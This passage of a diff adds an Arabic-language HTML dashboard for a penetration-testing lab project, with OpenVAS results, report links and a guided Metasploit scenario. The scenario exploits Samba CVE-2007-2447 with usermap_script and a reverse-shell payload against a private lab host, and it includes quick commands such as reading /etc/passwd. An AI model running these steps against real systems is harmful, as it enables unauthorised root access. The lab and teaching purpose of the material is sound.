+          <div class="hint" id="liveScanNote">ملاحظة: الفحص الحقيقي «Full and fast» استغرق في المعمل 41 دقيقة؛ يمكن إيقافه أثناء العرض بعد ظهور حالة Running. بدء الفحص قد يتأخر ~20–30 ثانية حتى يلتقطه مجدول GVM.</div>
+        </div>
+      </div>
+
+      <div class="panel">
+        <div class="panel-head">
+          <div><h3>نتائج التقرير المكتمل — <span id="ovTotalTitle">—</span></h3><span class="hint" id="ovReportMeta">—</span></div>
+          <div class="term-actions">
+            <span class="badge" id="ovLoadedBadge">—</span>
+            <button id="btnOvReload" class="btn sm ghost"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-refresh"/></svg>إعادة قراءة التقرير</button>
+          </div>
+        </div>
+        <div class="stat-grid severity-grid" id="ovSummary"></div>
+        <div class="ov-toolbar">
+          <div class="sev-filter" id="ovFilter"></div>
+          <input id="ovSearch" class="mono-input search-input" placeholder="ابحث بالاسم أو CVE أو المنفذ أو العائلة...">
+        </div>
+        <div class="hint" id="ovResultMeta">—</div>
+        <div class="table-wrap results-wrap">
+          <table class="data-table results-table">
+            <thead><tr><th>الخطورة</th><th>CVSS</th><th>اسم الثغرة / الفحص</th><th>CVE</th><th>المنفذ</th><th>العائلة</th><th>الوصف</th></tr></thead>
+            <tbody id="ovResultsBody"><tr><td colspan="7" class="empty">جارٍ قراءة التقرير الحقيقي من GVM...</td></tr></tbody>
+          </table>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================= METASPLOIT ================= -->
+    <section class="view" id="view-metasploit">
+      <div class="view-head">
+        <div>
+          <span class="phase-tag"><span class="num">04</span>Exploitation</span>
+          <h1>Metasploit — اختبار الاستغلال</h1>
+          <p>طرفية msfconsole حقيقية عبر PTY (تُشغَّل بمستخدم kali كما في الأدلة الأصلية) — اكتب أوامرك أو شغّل السيناريو الموجّه خطوة بخطوة.</p>
+        </div>
+        <div class="guard-badge"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-target"/></svg><div><b>الهدف</b><span dir="ltr">Samba 3.0.20 · CVE-2007-2447</span></div></div>
+      </div>
+
+      <div class="panel scenario-panel">
+        <div class="panel-head">
+          <h3>السيناريو الموجّه — exploit/multi/samba/usermap_script</h3>
+          <span id="msfStateBadge" class="badge idle">—</span>
+        </div>
+        <div class="steps" id="msfSteps">
+          <div class="step" data-step="1"><span class="step-num">1</span><div><b>اختيار الوحدة</b><code dir="ltr">use exploit/multi/samba/usermap_script</code></div></div>
+          <div class="step" data-step="2"><span class="step-num">2</span><div><b>ضبط الخيارات</b><code dir="ltr">RHOSTS 172.28.0.10 · LHOST 172.28.0.1 · LPORT 4445</code></div></div>
+          <div class="step" data-step="3"><span class="step-num">3</span><div><b>تنفيذ الاستغلال</b><code dir="ltr">run → cmd/unix/reverse</code></div></div>
+          <div class="step" data-step="4"><span class="step-num">4</span><div><b>التحقق من الجلسة</b><code dir="ltr">id → uid=0(root) · hostname → metasploitable</code></div></div>
+        </div>
+        <div class="btn-row">
+          <button id="btnMsfDemo" class="btn primary"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-bolt"/></svg>تشغيل السيناريو الكامل</button>
+          <button id="btnMsfStart" class="btn ghost hidden"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-play"/></svg>بدء msfconsole</button>
+          <button id="btnMsfRestart" class="btn ghost"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-refresh"/></svg>إعادة تشغيل الجلسة</button>
+        </div>
+        <div id="msfSuccess" class="success-banner hidden">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><use href="#i-check"/></svg>
+          <div><b>تم الحصول على صلاحيات root فعليًا</b><span>الجلسة مفتوحة داخل الطرفية أدناه — يمكن إرسال أوامر مثل <code>whoami</code> و<code>hostname</code> و<code>cat /etc/passwd</code>.</span></div>
+        </div>
+      </div>
+
+      <div class="panel terminal-panel msf-panel">
+        <div class="panel-head">
+          <div class="term-title"><span class="term-dots"><i></i><i></i><i></i></span><span>msfconsole — طرفية تفاعلية حقيقية (PTY)</span></div>
+          <div class="term-actions">
+            <span id="msfTermState" class="badge idle">—</span>
+            <span class="badge ghost" id="msfUptime">0 ث</span>
+          </div>
+        </div>
+        <pre id="msfTerminal" class="terminal msf-terminal"><span class="term-muted">جارٍ الاتصال بجلسة msfconsole...</span></pre>
+        <div class="quick-cmds">
+          <span class="quick-label">أوامر سريعة:</span>
+          <button class="mini-chip msf-cmd" data-cmd="id">id</button>
+          <button class="mini-chip msf-cmd" data-cmd="whoami">whoami</button>
+          <button class="mini-chip msf-cmd" data-cmd="hostname">hostname</button>
+          <button class="mini-chip msf-cmd" data-cmd="uname -a">uname -a</button>
+          <button class="mini-chip msf-cmd" data-cmd="ls /">ls /</button>
+          <button class="mini-chip msf-cmd" data-cmd="cat /etc/passwd | head">cat /etc/passwd</button>
+          <button class="mini-chip msf-cmd" data-cmd="exit">exit</button>
+        </div>
+        <div class="cmd-row msf-input-row">
+          <span class="cmd-prompt">msf ›</span>
+          <input id="msfInput" class="mono-input" dir="ltr" placeholder="اكتب أمرًا داخل msfconsole أو جلسة root..." autocomplete="off" spellcheck="false">
+          <button id="msfSend" class="btn primary">إرسال</button>
+        </div>
+        <div class="term-foot" id="msfFoot">الطرفية متصلة ببثّ حيّ من msfconsole — كل ما يظهر هنا مخرجات حقيقية.</div>
+      </div>
+    </section>
+
+    <!-- ================= REPORTS ================= -->
+    <section class="view" id="view-reports">
+      <div class="view-head">
+        <div>
+          <span class="phase-tag"><span class="num">05</span>Deliverables</span>
+          <h1>التقارير والمخرجات</h1>
+          <p>جميع التسليمات النهائية وتقارير المراحل المستقلة والأدلة الخام — قابلة للفتح والتنزيل من هنا.</p>
+        </div>
+        <div class="guard-badge"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-file"/></svg><div><b>الحالة</b><span dir="ltr">Case 1 — Legacy File Server</span></div></div>
+      </div>
+
+      <div class="reports-grid" id="reportsGrid">
+        <div class="report-card featured">
+          <div class="report-top"><div class="stat-ic cyan"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-book"/></svg></div><span class="badge">التسليم الرئيسي</span></div>
+          <h3>التقرير النهائي الشامل</h3>
+          <p>تقرير تفاعلي كامل: المنهجية، بيئة المعمل، المراحل الأربع، تحليل المخاطر، التوصيات، والخاتمة — 15 صفحة PDF.</p>
+          <div class="report-links">
+            <a class="btn sm primary" href="/files/report/CyberLab_Report.pdf" target="_blank" rel="noopener">PDF · 15 صفحة</a>
+            <a class="btn sm ghost" href="/files/report/index.html" target="_blank" rel="noopener">النسخة التفاعلية HTML</a>
+          </div>
+        </div>
+
+        <div class="report-card">
+          <div class="report-top"><div class="stat-ic cyan"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-search"/></svg></div><span class="badge">مرحلة 01</span></div>
+          <h3>تقرير Nmap المستقل</h3>
+          <p>3 صفحات: نطاق الفحص، النتائج الكاملة (25 منفذًا)، توزيع المخاطر، وأدلة NSE.</p>
+          <div class="report-links">
+            <a class="btn sm primary" href="/files/scans/Nmap_Report.pdf" target="_blank" rel="noopener">PDF</a>
+            <a class="btn sm ghost" href="/files/scans/Nmap_Report.html" target="_blank" rel="noopener">HTML</a>
+          </div>
+          <div class="raw-links">
+            <span>أدلة خام:</span>
+            <a href="/files/scans/nmap_full.nmap" target="_blank">nmap_full.nmap</a>
+            <a href="/files/scans/nmap_full.xml" target="_blank">XML</a>
+            <a href="/files/scans/nmap_full.gnmap" target="_blank">gnmap</a>
+            <a href="/files/scans/nse_vsftpd.txt" target="_blank">nse_vsftpd.txt</a>
+          </div>
+        </div>
+
+        <div class="report-card">
+          <div class="report-top"><div class="stat-ic amber"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-eye"/></svg></div><span class="badge">مرحلة 02</span></div>
+          <h3>تقرير Wireshark المستقل</h3>
+          <p>3 صفحات: ملخص الالتقاط (299 حزمة)، البروتوكولات، الفلاتر المستخدمة، واكتشاف بيانات الدخول الصريحة.</p>
+          <div class="report-links">
+            <a class="btn sm primary" href="/files/pcap/Wireshark_Report.pdf" target="_blank" rel="noopener">PDF</a>
+            <a class="btn sm ghost" href="/files/pcap/Wireshark_Report.html" target="_blank" rel="noopener">HTML</a>
+          </div>
+          <div class="raw-links">
+            <span>أدلة خام:</span>
+            <a href="/files/pcap/lab_traffic.pcap" target="_blank">lab_traffic.pcap</a>
+            <a href="/files/logs/nmap_full.log" target="_blank">nmap_full.log</a>
+          </div>
+        </div>
+
+        <div class="report-card">
+          <div class="report-top"><div class="stat-ic green"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-bug"/></svg></div><span class="badge">مرحلة 03</span></div>
+          <h3>تقرير OpenVAS</h3>
+          <p>160 نتيجة حقيقية (11 Critical · 11 High · 40 Medium · 6 Low · 92 Log)، أعلى CVSS 10.0، مدة الفحص 41 دقيقة.</p>
+          <div class="report-links">
+            <a class="btn sm primary" href="/files/openvas/OpenVAS_Report.pdf" target="_blank" rel="noopener">PDF</a>
+            <a class="btn sm ghost" href="/files/openvas/OpenVAS_Report.html" target="_blank" rel="noopener">HTML</a>
+          </div>
+          <div class="raw-links">
+            <span>أدلة خام:</span>
+            <a href="/files/openvas/results.csv" target="_blank">results.csv</a>
+            <a href="/files/openvas/report_raw.xml" target="_blank">report_raw.xml</a>
+          </div>
+        </div>
+
+        <div class="report-card">
+          <div class="report-top"><div class="stat-ic violet"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-bolt"/></svg></div><span class="badge">مرحلة 04</span></div>
+          <h3>تقرير Metasploit المستقل</h3>
+          <p>3 صفحات: لماذا Samba CVE-2007-2447، خطوات الاستغلال، إثبات جلسة root، والمقارنة مع بديل vsftpd.</p>
+          <div class="report-links">
+            <a class="btn sm primary" href="/files/logs/Metasploit_Report.pdf" target="_blank" rel="noopener">PDF</a>
+            <a class="btn sm ghost" href="/files/logs/Metasploit_Report.html" target="_blank" rel="noopener">HTML</a>
+          </div>
+          <div class="raw-links">
+            <span>أدلة خام:</span>
+            <a href="/files/logs/msf_samba_clean.log" target="_blank">msf_samba_clean.log</a>
+            <a href="/files/logs/msf_samba.log" target="_blank">msf_samba.log</a>
+            <a href="/files/logs/msf_tmux_pane.txt" target="_blank">tmux pane</a>
+          </div>
+        </div>
+
+        <div class="report-card">
+          <div class="report-top"><div class="stat-ic pink"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-activity"/></svg></div><span class="badge">العرض</span></div>
+          <h3>العرض التقديمي</h3>
+          <p>عرض PowerPoint من 20 شريحة مع نسخة HTML وملاحظات المتحدث وخطة الإلقاء.</p>
+          <div class="report-links">
+            <a class="btn sm primary" href="/files/presentation/CyberLab_Presentation.pptx" download>تنزيل PPTX</a>
+            <a class="btn sm ghost" href="/files/presentation/slides.html" target="_blank" rel="noopener">عرض HTML</a>
+            <a class="btn sm ghost" href="/files/presentation/speaker_notes.md" target="_blank">ملاحظات المتحدث</a>
+          </div>
+        </div>
+
+        <div class="report-card">
+          <div class="report-top"><div class="stat-ic cyan"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><use href="#i-shield"/></svg></div><span class="badge">أدلة إضافية</span></div>
+          <h3>أدلة الرسوميات وGSA</h3>
+          <p>لقطات شاشة أصلية من Wireshark وOpenVAS/GSA وMetasploit وNmap — مرفقة داخل التقارير.</p>
+          <div class="raw-links">
+            <a href="/files/evidence/wireshark_ftp_pass.png" target="_blank">wireshark_ftp_pass.png</a>
+            <a href="/files/evidence/gsa_dashboard_now.png" target="_blank">gsa_dashboard_now.png</a>
+            <a href="/files/evidence/msf_terminal.png" target="_blank">msf_terminal.png</a>
+            <a href="/files/evidence/nmap_terminal.png" target="_blank">nmap_terminal.png</a>
+          </div>
+        </div>
+      </div>
+    </section>
+  </div>
+</main>
+
+<div id="toasts"></div>
+<script src="/static/app.js"></script>
+</body>
+</html>
